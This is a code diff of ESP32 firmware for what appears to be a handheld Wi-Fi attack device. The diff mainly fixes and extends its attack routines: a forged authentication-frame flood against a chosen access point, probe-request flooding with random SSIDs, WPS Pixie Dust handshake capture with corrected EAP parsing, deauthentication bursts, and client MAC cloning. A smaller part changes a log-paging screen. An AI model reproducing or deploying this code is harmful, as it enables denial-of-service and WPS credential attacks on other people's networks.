-    snprintf(cnt, sizeof(cnt), "%d saved - newest first", n);
+    char cnt[40];
+    snprintf(cnt, sizeof(cnt), "%d saved  page %d/%d", total, page + 1, pages);
     t.drawString(cnt, 12, 38, 1);
+    if (total > perPage) {
+      t.setTextColor(C_GREEN, C_BG);
+      if (page > 0) t.drawString("^", W - 18, 52, 2);
+      if (page + 1 < pages) t.drawString("v", W - 18, 168, 2);
+    }
 
     int y = 54;
-    for (int i = 0; i < n; i++) {
-      int split = lines[i].indexOf(" | ");
-      String left = split >= 0 ? lines[i].substring(0, split) : lines[i];
-      String right = split >= 0 ? lines[i].substring(split + 3) : "";
+    for (int r = 0; r < n; r++) {
+      const String &ln = lines[first + r];
+      int split = ln.indexOf(" | ");
+      String left = split >= 0 ? ln.substring(0, split) : ln;
+      String right = split >= 0 ? ln.substring(split + 3) : "";
 
       char lbuf[40];
       char rbuf[44];
       ui.textFit(left.c_str(), lbuf, sizeof(lbuf), 104, 1);
-      ui.textFit(right.c_str(), rbuf, sizeof(rbuf), W - 132, 1);
-      t.setTextColor(i == 0 ? C_AMBER : C_TEXT, C_BG);
+      ui.textFit(right.c_str(), rbuf, sizeof(rbuf), W - 160, 1);
+      bool newest = (page == 0 && r == 0);
+      t.setTextColor(newest ? C_AMBER : C_TEXT, C_BG);
       t.drawString(lbuf, 12, y, 1);
       if (right.length()) {
-        t.setTextColor(i == 0 ? C_GOOD : C_MUTED, C_BG);
+        t.setTextColor(newest ? C_GOOD : C_MUTED, C_BG);
         t.drawString(rbuf, 124, y, 1);
       }
       y += 16;
     }
 
-    ui.footer("TAP = CLEAR ALL      < = BACK");
+    ui.footer("TAP = CLEAR   GUTTER = PAGE");
     int x, ytap;
     bool got = ui.waitTap(x, ytap, true);
     if (!got || (x < 48 && ytap < HEADER_H)) return;
+    if (x >= W - 28 && total > perPage) {
+      if (ytap < H / 2) { if (page > 0) page--; }
+      else { if (page + 1 < pages) page++; }
+      continue;
+    }
 
     static const char *opts[] = {"KEEP", "CLEAR ALL"};
     int c = ui.menu("CLEAR LOG?", opts, 2, true);
@@ -3378,38 +4079,43 @@ void randomMac(uint8_t *m) {
   m[0] = (m[0] & 0xFE) | 0x02;  // locally administered, unicast
 }
 
-void sendAuthFrame(const uint8_t *ap) {
+bool sendAuthFrame(const uint8_t *ap) {
   uint8_t f[30] = {0};
   f[0] = 0xB0;  // authentication
   f[1] = 0x00;
-  memset(f + 4, 0xFF, 6);
+  memcpy(f + 4, ap, 6);   // DA = AP; auth is a unicast exchange
   randomMac(f + 10);
   memcpy(f + 16, ap, 6);
-  f[22] = gLoadSeq >> 8;
-  f[23] = gLoadSeq & 0xFF;
+  f[22] = gLoadSeq & 0xFF;
+  f[23] = gLoadSeq >> 8;
   gLoadSeq += 0x10;
   f[24] = 0x00; f[25] = 0x00;  // open system
   f[26] = 0x01; f[27] = 0x00;  // transaction seq 1
   f[28] = 0x00; f[29] = 0x00;  // status 0
-  rawTx(f, sizeof(f));
+  return rawTx(f, sizeof(f));
 }
 
-void sendProbeFrame() {
-  uint8_t f[40] = {0};
+bool sendProbeFrame(uint8_t ch) {
+  uint8_t f[64] = {0};
   f[0] = 0x40;  // probe request
   f[1] = 0x00;
   memset(f + 4, 0xFF, 6);
   randomMac(f + 10);
   memset(f + 16, 0xFF, 6);
-  f[22] = gLoadSeq >> 8;
-  f[23] = gLoadSeq & 0xFF;
+  f[22] = gLoadSeq & 0xFF;
+  f[23] = gLoadSeq >> 8;
   gLoadSeq += 0x10;
-  f[24] = 0x00; f[25] = 0x04;  // SSID IE, len 4
-  f[26] = 'N'; f[27] = 'U'; f[28] = 'L'; f[29] = 'L';
-  f[30] = 0x01; f[31] = 0x02;  // rates
-  f[32] = 0x82; f[33] = 0x84;
-  f[34] = 0x03; f[35] = 0x01; f[36] = 0x01;  // DS param
-  rawTx(f, 37);
+  static const char cs[] =
+      "abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789";
+  uint8_t sl = 4 + (uint8_t)(esp_random() % 9);
+  f[24] = 0x00;               // SSID IE
+  f[25] = sl;
+  for (int i = 0; i < sl; i++) f[26 + i] = cs[esp_random() % (sizeof(cs) - 1)];
+  uint8_t *p = f + 26 + sl;
+  *p++ = 0x01; *p++ = 0x02;   // rates
+  *p++ = 0x82; *p++ = 0x84;
+  *p++ = 0x03; *p++ = 0x01; *p++ = ch;  // DS param
+  return rawTx(f, (int)(p - f));
 }
 }  // namespace
 
@@ -3424,26 +4130,33 @@ void authLoad(UI &ui) {
   t.setTextDatum(TL_DATUM);
   t.setTextColor(C_MUTED, C_BG);
   t.drawString("scanning...", 12, 48, 2);
-  int n = scanNets(nets, 24);
+  int n = scanNets(nets, 24, &ui);
+  if (n < 0) return;
   if (n <= 0) {
     t.setTextColor(C_BAD, C_BG);
     t.drawString("no networks", 12, 60, 2);
     ui.footer("BOOT = BACK");
     int x, y;
     ui.waitTap(x, y, true);
+    ui.waitRelease(400);
+    restoreWifiDefaults();
+    WiFi.mode(WIFI_OFF);
     return;
   }
-  int sel = selectNetwork(ui, nets, n, "TEST TARGET");
-  if (sel < 0) return;
+  int sel = selectNetwork(ui, nets, n, "FLOOD TARGET");
+  if (sel < 0) {
+    ui.waitRelease(400);
+    restoreWifiDefaults();
+    WiFi.mode(WIFI_OFF);
+    return;
+  }
 
   uint8_t ap[6];
   memcpy(ap, nets[sel].bssid, 6);
   uint8_t ch = nets[sel].ch;
   String ssid = nets[sel].ssid;
 
-  WiFi.mode(WIFI_STA);
-  WiFi.disconnect();
-  delay(100);
+  carrierAp();
   esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
 
   uint32_t sent = 0;
@@ -3451,14 +4164,20 @@ void authLoad(UI &ui) {
   uint32_t lastDraw = 0;
   uint32_t start = millis();
 
-  while (digitalRead(0) == HIGH) {
+  bool stop = false;
+  while (digitalRead(0) == HIGH && !stop) {
+    if (ui.exitRequested(true)) break;
     if (ui.touch().pressed()) {
       ui.waitRelease(400);
       break;
     }
     for (int i = 0; i < 40; i++) {
-      sendAuthFrame(ap);
-      sent++;
+      if ((i & 7) == 0 && ui.exitRequested(true)) {
+        stop = true;
+        break;
+      }
+      if (sendAuthFrame(ap)) sent++;
+      if ((i & 7) == 7) yield();
     }
     if (millis() - lastDraw > 250) {
       lastDraw = millis();
@@ -3491,6 +4210,8 @@ void authLoad(UI &ui) {
     }
     delay(1);
   }
+  ui.waitRelease(400);
+  restoreWifiDefaults();
   WiFi.mode(WIFI_OFF);
   (void)last;
   while (digitalRead(0) == LOW) delay(10);
@@ -3501,25 +4222,29 @@ void probeLoad(UI &ui) {
   int W = t.width();
   int H = t.height();
 
-  WiFi.mode(WIFI_STA);
-  WiFi.disconnect();
-  delay(120);
+  carrierAp();
   esp_wifi_set_channel(6, WIFI_SECOND_CHAN_NONE);
 
   uint32_t sent = 0;
   uint32_t lastDraw = 0;
   uint32_t start = millis();
-  uint8_t hop = 1;
+  uint8_t hop = 6;
   uint32_t hopAt = millis();
 
-  while (digitalRead(0) == HIGH) {
+  bool stop = false;
+  while (digitalRead(0) == HIGH && !stop) {
+    if (ui.exitRequested(true)) break;
     if (ui.touch().pressed()) {
       ui.waitRelease(400);
       break;
     }
     for (int i = 0; i < 30; i++) {
-      sendProbeFrame();
-      sent++;
+      if ((i & 7) == 0 && ui.exitRequested(true)) {
+        stop = true;
+        break;
+      }
+      if (sendProbeFrame(hop)) sent++;
+      if ((i & 7) == 7) yield();
     }
     if (millis() - hopAt > 200) {
       hopAt = millis();
@@ -3548,6 +4273,8 @@ void probeLoad(UI &ui) {
     }
     delay(1);
   }
+  ui.waitRelease(400);
+  restoreWifiDefaults();
   WiFi.mode(WIFI_OFF);
   (void)start;
   while (digitalRead(0) == LOW) delay(10);
@@ -3601,17 +4328,16 @@ void IRAM_ATTR pixieCb(void *buf, wifi_promiscuous_pkt_type_t type) {
   if ((f[0] & 0x0C) != 0x08) return;             // data
   int hdr = 24;
   if (f[0] & 0x80) hdr += 2;                     // QoS
-  if (len < hdr + 8 + 4) return;
+  if (len < hdr + 20) return;
   const uint8_t *llc = f + hdr;
   if (llc[0] != 0xAA || llc[1] != 0xAA || llc[6] != 0x88 || llc[7] != 0x8E)
     return;
   const uint8_t *eap = llc + 8;
-  if (eap[1] != 3) return;                       // EAP packet
-  if (len < hdr + 19) return;
-  const uint8_t *wsc = eap + 4;
-  if (wsc[0] != 0xFE || wsc[4] != 0x00 || wsc[5] != 0x37 || wsc[6] != 0x2A)
-    return;
-  const uint8_t *tlv = wsc + 11;
+  if (eap[1] != 0) return;                       // EAPOL type 0: EAP packet
+  const uint8_t *wsc = eap + 4;                  // EAP header
+  if (wsc[4] != 0xFE || wsc[5] != 0x00 || wsc[6] != 0x37 || wsc[7] != 0x2A)
+    return;                                      // EAP expanded WSC vendor id
+  const uint8_t *tlv = wsc + 12;
   int end = hdr + 8 + 4 + (int)((eap[2] << 8) | eap[3]);
   if (end > len) end = len;
 
@@ -3663,13 +4389,34 @@ void wpsPixie(UI &ui) {
   esp_wifi_set_promiscuous_rx_cb(wpsSniffer);
   esp_wifi_set_promiscuous(true);
   uint32_t start = millis();
-  while (millis() - start < 9000 && digitalRead(0) == HIGH) {
+  bool scanCancelled = false;
+  while (millis() - start < 9000) {
+    if (digitalRead(0) == LOW) {
+      scanCancelled = true;
+      break;
+    }
+    if (ui.exitRequested(true)) {
+      scanCancelled = true;
+      break;
+    }
+    if (ui.touch().pressed()) {
+      ui.waitRelease(400);
+      scanCancelled = true;
+      break;
+    }
     int ch = 1 + ((millis() - start) / 500) % 13;
     esp_wifi_set_channel(ch, WIFI_SECOND_CHAN_NONE);
     delay(40);
   }
   esp_wifi_set_promiscuous(false);
   esp_wifi_set_promiscuous_rx_cb(nullptr);
+  while (digitalRead(0) == LOW) delay(10);
+  if (scanCancelled) {
+    ui.waitRelease(400);
+    restoreWifiDefaults();
+    WiFi.mode(WIFI_OFF);
+    return;
+  }
 
   WpsAp results[24];
   int count;
@@ -3687,22 +4434,48 @@ void wpsPixie(UI &ui) {
     ui.footer("BOOT = BACK");
     int x, y;
     ui.waitTap(x, y, true);
+    ui.waitRelease(400);
+    restoreWifiDefaults();
     WiFi.mode(WIFI_OFF);
     return;
   }
 
   const char *labels[24];
-  for (int i = 0; i < count; i++) labels[i] = results[i].ssid[0] ? results[i].ssid : "(hidden)";
-  int sel = ui.menu("PIXIE TARGET", labels, count, true);
+  int pick[24];
+  int named = 0;
+  for (int i = 0; i < count; i++) {
+    if (!results[i].ssid[0]) continue;
+    labels[named] = results[i].ssid;
+    pick[named] = i;
+    named++;
+  }
+  if (named == 0) {
+    t.fillScreen(C_BG);
+    ui.header("WPS CAPTURE", true);
+    t.setTextDatum(TL_DATUM);
+    t.setTextColor(C_BAD, C_BG);
+    t.drawString("No named WPS APs.", 12, 60, 2);
+    ui.footer("BOOT = BACK");
+    int x, y;
+    ui.waitTap(x, y, true);
+    ui.waitRelease(400);
+    restoreWifiDefaults();
+    WiFi.mode(WIFI_OFF);
+    return;
+  }
+  int sel = ui.menu("PIXIE TARGET", labels, named, true);
   if (sel < 0) {
+    ui.waitRelease(400);
+    restoreWifiDefaults();
     WiFi.mode(WIFI_OFF);
     return;
   }
 
-  uint8_t ch = results[sel].ch;
+  int choice = pick[sel];
+  uint8_t ch = results[choice].ch;
   String ssid = labels[sel];
   uint8_t bssid[6];
-  memcpy(bssid, results[sel].bssid, 6);
+  memcpy(bssid, results[choice].bssid, 6);
 
   portENTER_CRITICAL(&gPixieMux);
   memset(&gPixie, 0, sizeof(gPixie));
@@ -3715,7 +4488,24 @@ void wpsPixie(UI &ui) {
 
   esp_wps_config_t cfg = WPS_CONFIG_INIT_DEFAULT(WPS_TYPE_PIN);
   bool wpsOk = (esp_wifi_wps_enable(&cfg) == ESP_OK);
-  esp_err_t st = esp_wifi_wps_start(0);
+  esp_err_t st = wpsOk ? esp_wifi_wps_start(0) : ESP_FAIL;
+  if (!wpsOk || st != ESP_OK) {
+    if (wpsOk) esp_wifi_wps_disable();
+    restoreWifiDefaults();
+    WiFi.mode(WIFI_OFF);
+    t.fillScreen(C_BG);
+    ui.header("WPS CAPTURE", true);
+    t.setTextDatum(TL_DATUM);
+    t.setTextColor(C_BAD, C_BG);
+    t.drawString("WPS start failed.", 12, 60, 2);
+    t.setTextColor(C_MUTED, C_BG);
+    t.drawString("tap or BOOT to return", 12, 90, 1);
+    ui.footer("TAP / BOOT = BACK");
+    int fx, fy;
+    ui.waitTap(fx, fy, true);
+    ui.waitRelease(400);
+    return;
+  }
 
   delay(60);
   wifi_promiscuous_filter_t df;
@@ -3727,6 +4517,7 @@ void wpsPixie(UI &ui) {
   uint32_t began = millis();
   uint32_t lastDraw = 0;
   while (digitalRead(0) == HIGH) {
+    if (ui.exitRequested(true)) break;
     if (ui.touch().pressed()) {
       ui.waitRelease(400);
       break;
@@ -3801,8 +4592,9 @@ void wpsPixie(UI &ui) {
 
   esp_wifi_set_promiscuous(false);
   esp_wifi_set_promiscuous_rx_cb(nullptr);
-  esp_wifi_wps_disable();
   if (wpsOk) esp_wifi_wps_disable();
+  ui.waitRelease(400);
+  restoreWifiDefaults();
   WiFi.mode(WIFI_OFF);
   while (digitalRead(0) == LOW) delay(10);
 }
@@ -3816,10 +4608,15 @@ void sniffStart(const uint8_t *ap, uint8_t ch) {
 void sniffStop() { stopClientSniff(); }
 
 int sniffCopy(ClientRef *out, int max) {
+  if (!out || max <= 0) return 0;
   ClientInfo tmp[80];
   int n = copyClients(tmp, 80);
   if (n > max) n = max;
-  memcpy(out, tmp, (size_t)n * sizeof(ClientInfo));
+  for (int i = 0; i < n; i++) {
+    memcpy(out[i].mac, tmp[i].mac, 6);
+    memcpy(out[i].ap, tmp[i].ap, 6);
+    out[i].ch = tmp[i].ch;
+  }
   return n;
 }
 
@@ -3827,6 +4624,16 @@ void sendDeauth(const ClientRef &c) {
   static uint16_t seq;
   uint16_t s = seq++;
   sendDeauthBurst(c.mac, c.ap, c.ch, s);
+}
+
+void sniffSetCloneMac(const uint8_t *mac) {
+  if (mac) memcpy(gCloneMac, mac, 6);
+}
+
+bool sniffAssocPending() {
+  bool pending = gAssocPending;
+  gAssocPending = false;
+  return pending;
 }
 
 }  // namespace wifi_tests
